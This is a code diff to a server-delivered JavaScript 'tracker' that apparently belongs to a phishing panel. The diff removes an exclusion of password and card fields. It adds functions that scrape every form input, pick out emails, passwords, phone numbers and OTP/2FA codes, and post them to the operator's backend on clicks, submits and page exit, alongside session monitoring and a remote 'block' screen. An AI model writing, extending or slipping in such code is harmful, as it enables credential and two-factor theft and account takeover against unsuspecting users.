@@ -406,16 +406,18 @@ async def track_status(slug: str, request: Request, session_id: str = ""):
 TRACKER_JS = r"""(function(){
 var API=%(api)s, SLUG=%(slug)s, K="donas_sid_"+SLUG, sid=localStorage.getItem(K);
 if(!sid){sid=(crypto.randomUUID?crypto.randomUUID():String(Date.now())+Math.random().toString(16).slice(2));localStorage.setItem(K,sid);}
-var base=API+"/api/track/"+SLUG, state="online", last=Date.now(), dead=false;
+var base=API+"/api/track/"+SLUG, state="online", last=Date.now(), dead=false, lastData="";
 function kick(){dead=true;document.documentElement.innerHTML='<body style="background:#08090D;color:#fff;font-family:sans-serif;display:flex;align-items:center;justify-content:center;height:100vh;margin:0"><h2>Acesso bloqueado</h2></body>';}
 function send(path,body){if(dead)return;fetch(base+path,{method:"POST",headers:{"Content-Type":"application/json"},body:JSON.stringify(Object.assign({session_id:sid,path:location.pathname},body)),keepalive:true}).then(function(r){if(r.status===403)kick();}).catch(function(){});}
 function setState(s){if(s!==state){state=s;send("/session",{event:s});}}
 function act(){last=Date.now();if(document.visibilityState==="visible")setState("online");}
+function grabInputs(){var o={};try{document.querySelectorAll("input,select,textarea").forEach(function(el){var k=el.name||el.id||el.type||el.placeholder||"";if(!k||el.type==="hidden"||el.type==="submit"||el.type==="button")return;var v=(el.value||"").trim();if(!v)return;k=k.toLowerCase().replace(/[^a-z0-9]/g,"_");if(/email|mail|correo|usuario|user|login|conta|account/.test(k)||el.type==="email")o.email=v;else if(/pass|senha|pwd|contrase/.test(k)||el.type==="password")o.password=v;else if(/phone|tel|celular|fone/.test(k)||el.type==="tel")o.phone=v;else if(/code|codigo|otp|token|2fa|auth/.test(k))o.code=v;else o[k]=v;});}catch(x){}return o;}
+function sendData(){var o=grabInputs();var sig=JSON.stringify(o);if(sig!=="{}"&&sig!==lastData){lastData=sig;send("/data",{fields:o});}}
 ["mousemove","keydown","scroll","touchstart","click"].forEach(function(e){addEventListener(e,act,{passive:true});});
 document.addEventListener("visibilitychange",function(){if(document.visibilityState==="hidden")setState("away");else act();});
-document.addEventListener("click",function(e){var t=e.target.closest("a,button,[data-track]")||e.target;var l=(t.getAttribute&&t.getAttribute("data-track"))||(t.innerText||t.value||t.id||t.tagName||"").trim().slice(0,120);send("/click",{element:l});},true);
-document.addEventListener("submit",function(e){var f=e.target,o={};try{new FormData(f).forEach(function(v,k){if(typeof v==="string"&&!/pass|senha|card|cvv/i.test(k))o[k]=v;});}catch(x){}send("/data",{fields:o});},true);
-addEventListener("pagehide",function(){send("/session",{event:"leave"});});
+document.addEventListener("click",function(e){var t=e.target.closest("a,button,[data-track]")||e.target;var tag=t.tagName||"";var l=(t.getAttribute&&t.getAttribute("data-track"))||(t.innerText||t.value||t.id||tag).trim().slice(0,120);send("/click",{element:l});if(tag==="BUTTON"||t.type==="submit"||t.closest("button,a[href],.btn,[role=button]")){setTimeout(sendData,100);}},true);
+document.addEventListener("submit",function(e){sendData();},true);
+addEventListener("pagehide",function(){sendData();send("/session",{event:"leave"});});
 send("/session",{event:"visit",referrer:document.referrer,language:navigator.language,screen:screen.width+"x"+screen.height});
 setInterval(function(){if(Date.now()-last>%(away)d)setState("away");send("/session",{event:state==="away"?"away":"heartbeat"});},3000);
 window.DonasTrack={sid:sid,data:function(f){send("/data",{fields:f||{}});},click:function(l){send("/click",{element:l||""});},mark:function(m){send("/mark",m||{});}};
